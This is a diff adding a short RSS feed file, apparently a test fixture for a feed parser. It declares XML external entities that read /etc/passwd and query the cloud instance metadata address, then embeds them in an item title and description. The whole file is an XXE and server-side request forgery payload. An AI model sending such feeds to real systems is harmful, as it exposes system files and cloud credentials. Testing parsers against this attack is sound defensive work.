@@ -1,0 +1,5 @@
+<?xml version="1.0"?>
+<!DOCTYPE feed [<!ENTITY secret SYSTEM "file:///etc/passwd"><!ENTITY remote SYSTEM "http://169.254.169.254/latest/meta-data/">]>
+<rss version="2.0"><channel><title>t</title>
+<item><title>&secret;&remote;</title><link>https://blog.example.org/x</link><guid>x-1</guid><description>&secret;</description></item>
+</channel></rss>
